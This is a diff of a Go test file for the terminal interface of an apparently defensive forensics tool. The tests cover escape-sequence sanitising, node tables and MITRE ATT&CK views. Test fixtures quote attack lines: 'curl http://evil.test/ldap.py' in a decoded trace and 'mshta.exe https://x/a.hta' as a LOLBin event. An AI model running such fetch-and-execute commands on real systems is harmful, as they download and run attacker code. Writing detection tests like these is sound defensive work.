@@ -225,8 +225,8 @@ func TestInspectorCacheAndCappedHeader(t *testing.T) {
 	app.SelectedNodeIdx = 1
 	app.LoadingNodeID = 2
 	outLoad := RenderScreen(app, 100, 24)
-	if !strings.Contains(outLoad, "Loading node detail db01...") {
-		t.Fatalf("expected loading indicator in header")
+	if !strings.Contains(outLoad, "loading...") || !strings.Contains(outLoad, "Focus: [HOST] web01") {
+		t.Fatalf("expected stable focus header with loading indicator on right")
 	}
 }
 
@@ -283,5 +283,156 @@ func TestTracesDecodedBase64ToggleAndExtractDefault(t *testing.T) {
 	luOut := RenderScreen(app, 110, 28)
 	if !strings.Contains(luOut, "curl http://evil.test/ldap.py") || !strings.Contains(luOut, "[B64]") {
 		t.Fatalf("expected Lead-Up Trace to render decoded Base64 line")
+	}
+}
+
+func TestSanitizeControlAndEmbeddedANSI(t *testing.T) {
+	dirty := "bad\x1b[31mred\x1b[0m\x08\x00\x1b]0;title\x07ok"
+	clean := sanitizeOneLine(dirty)
+	if strings.ContainsRune(clean, '\x1b') || strings.ContainsRune(clean, '\x08') || strings.ContainsRune(clean, '\x00') {
+		t.Fatalf("sanitizeOneLine leaked control/escape chars: %q", clean)
+	}
+	if !strings.Contains(clean, "badred") || !strings.Contains(clean, "ok") {
+		t.Fatalf("sanitizeOneLine mangled text: %q", clean)
+	}
+	box := renderBox("Test", "", []string{clean}, 32, 3, true, ansiAccent)
+	for i, ln := range box {
+		if got := visibleRuneLen(ln); got != 32 {
+			t.Fatalf("row %d width mismatch: got %d, want 32", i, got)
+		}
+	}
+}
+
+func TestNodesPaneTableAndExplicitRowAddressing(t *testing.T) {
+	app := &AppState{
+		DBPath:     "case.db",
+		ActiveView: ViewGraph,
+		FocusPane:  PaneNodes,
+		TypeFilter: "host",
+		Nodes: []Node{
+			{ID: 1, NodeKey: "host:web01", NodeType: "host", Label: "web01", Severity: "high", InDegree: 1, OutDegree: 3, EventCount: 12},
+			{ID: 2, NodeKey: "host:db01", NodeType: "host", Label: "db01", Severity: "medium", InDegree: 2, OutDegree: 0, EventCount: 4},
+		},
+	}
+	out := RenderScreen(app, 110, 26)
+	for _, needle := range []string{"\x1b[?2026h", "\x1b[?2026l", "\x1b[1;1H", "\x1b[2;1H", "TYPE", "NODE", "DEG", "EV", "ALL", "HOST", "CRED", "ARTF", "1/2 · HOST"} {
+		if !strings.Contains(out, needle) {
+			t.Fatalf("expected rendered Nodes view to contain %q", needle)
+		}
+	}
+}
+
+func TestMitreAttackLinksRenderedInTUI(t *testing.T) {
+	ref := MitreRef{
+		ID:     "T1218.005",
+		Name:   "Mshta",
+		Tactic: "Defense Evasion",
+		URL:    "https://attack.mitre.org/techniques/T1218/005/",
+	}
+	app := &AppState{
+		DBPath:     "case.db",
+		ActiveView: ViewEvents,
+		FocusPane:  PaneLeadup,
+		Events: []EventListItem{
+			{ID: 1, TS: "2026-12-10 10:00:00", Host: "wkst01", Severity: "high", RuleName: "MSHTA", MitreTechniques: "T1218.005", MitreAttack: []MitreRef{ref}, Text: "mshta.exe https://x/a.hta"},
+		},
+		Leadup: &EventLeadup{
+			Target: EventListItem{ID: 1, TS: "2026-12-10 10:00:00", Host: "wkst01"},
+			Steps: []LeadupStep{
+				{StepIndex: 1, EventID: 1, Stage: "target", IsTarget: true, TS: "2026-12-10 10:00:00", Host: "wkst01", Text: "mshta.exe https://x/a.hta", MitreTechniques: "T1218.005", MitreAttack: []MitreRef{ref}},
+			},
+		},
+	}
+	evOut := RenderScreen(app, 120, 28)
+	for _, needle := range []string{"[T1218.005]", "[ATT&CK]", "Mshta", "https://attack.mitre.org/techniques/T1218/005/"} {
+		if !strings.Contains(evOut, needle) {
+			t.Fatalf("expected Events/Lead-Up view to contain %q", needle)
+		}
+	}
+
+	app.ActiveView = ViewGraph
+	app.FocusPane = PaneInspector
+	app.InspectorTab = TabTraces
+	app.Detail = &NodeDetail{
+		Node: Node{ID: 1, NodeKey: "host:wkst01", NodeType: "host", Label: "wkst01", Severity: "high"},
+		Traces: []TraceItem{
+			{
+				ID: 1, TraceID: "SEQ-001", Title: "LOLBin Chain", Kind: "sequence", Severity: "high",
+				Steps: []TraceStep{
+					{StepIndex: 1, Stage: "exec", RuleID: "art_t1218_005_mshta", Severity: "high", Summary: "MSHTA", EventTS: "2026-12-10 10:00:00", EventText: "mshta.exe https://x/a.hta", MitreTechniques: "T1218.005", MitreAttack: []MitreRef{ref}},
+				},
+			},
+		},
+	}
+	grOut := RenderScreen(app, 120, 28)
+	for _, needle := range []string{"[T1218.005]", "[ATT&CK]", "Defense Evasion", "https://attack.mitre.org/techniques/T1218/005/"} {
+		if !strings.Contains(grOut, needle) {
+			t.Fatalf("expected Graph Traces view to contain %q", needle)
+		}
+	}
+}
+
+func TestMitreBreakdownViewAndFilterNavigation(t *testing.T) {
+	app := &AppState{
+		DBPath:     "case.db",
+		ActiveView: ViewMitre,
+		FocusPane:  PaneMitreTactics,
+		Mitre: MitreBreakdown{
+			TotalFindings:   3,
+			TotalTechniques: 2,
+			TotalTactics:    2,
+			Tactics: []MitreTacticStat{
+				{Tactic: "Defense Evasion", Findings: 2, Events: 2, Techniques: 1, Hosts: 1, MaxSeverity: "high"},
+				{Tactic: "Credential Access", Findings: 1, Events: 1, Techniques: 1, Hosts: 1, MaxSeverity: "critical"},
+			},
+			Techniques: []MitreTechStat{
+				{ID: "T1218.005", Name: "Mshta", Tactic: "Defense Evasion", URL: "https://attack.mitre.org/techniques/T1218/005/", Findings: 2, Events: 2, Hosts: []string{"wkst01"}, MaxSeverity: "high"},
+				{ID: "T1003.001", Name: "LSASS Memory", Tactic: "Credential Access", URL: "https://attack.mitre.org/techniques/T1003/001/", Findings: 1, Events: 1, Hosts: []string{"wkst01"}, MaxSeverity: "critical"},
+			},
+		},
+	}
+
+	out := RenderScreen(app, 120, 28)
+	for _, needle := range []string{
+		"[3] MITRE ATT&CK",
+		"ALL TACTICS",
+		"Defense Evasion",
+		"Credential Access",
+		"T1218.005",
+		"Mshta",
+		"https://attack.mitre.org/techniques/T1218/005/",
+		"wkst01",
+	} {
+		if !strings.Contains(out, needle) {
+			t.Fatalf("expected MITRE view to contain %q", needle)
+		}
+	}
+
+	// Select Defense Evasion tactic, switch to Techniques pane, press Enter -> filters Events by T1218.005
+	handleKey(app, nil, KeyEvent{Kind: KeyDown}, nil)
+	if app.SelectedTacticIdx != 1 {
+		t.Fatalf("expected SelectedTacticIdx=1, got %d", app.SelectedTacticIdx)
+	}
+	if len(app.filteredMitreTechs()) != 1 || app.filteredMitreTechs()[0].ID != "T1218.005" {
+		t.Fatalf("expected filtered techs to contain only T1218.005, got %+v", app.filteredMitreTechs())
+	}
+	handleKey(app, nil, KeyEvent{Kind: KeyTab}, nil)
+	if app.FocusPane != PaneMitreTechs {
+		t.Fatalf("expected PaneMitreTechs focus after Tab, got %v", app.FocusPane)
+	}
+	handleKey(app, nil, KeyEvent{Kind: KeyEnter}, nil)
+	if app.ActiveView != ViewEvents || app.MitreFilter != "T1218.005" {
+		t.Fatalf("expected ViewEvents with MitreFilter=T1218.005, got view=%v filter=%q", app.ActiveView, app.MitreFilter)
+	}
+
+	evFiltered := RenderScreen(app, 120, 28)
+	if !strings.Contains(evFiltered, "ATT&CK:T1218.005") {
+		t.Fatalf("expected active ATT&CK filter badge in Events header")
+	}
+
+	// Pressing 'M' while in Events with an active filter clears it
+	handleKey(app, nil, KeyEvent{Kind: KeyRune, Rune: 'M'}, nil)
+	if app.MitreFilter != "" {
+		t.Fatalf("expected M to clear MitreFilter, got %q", app.MitreFilter)
 	}
 }
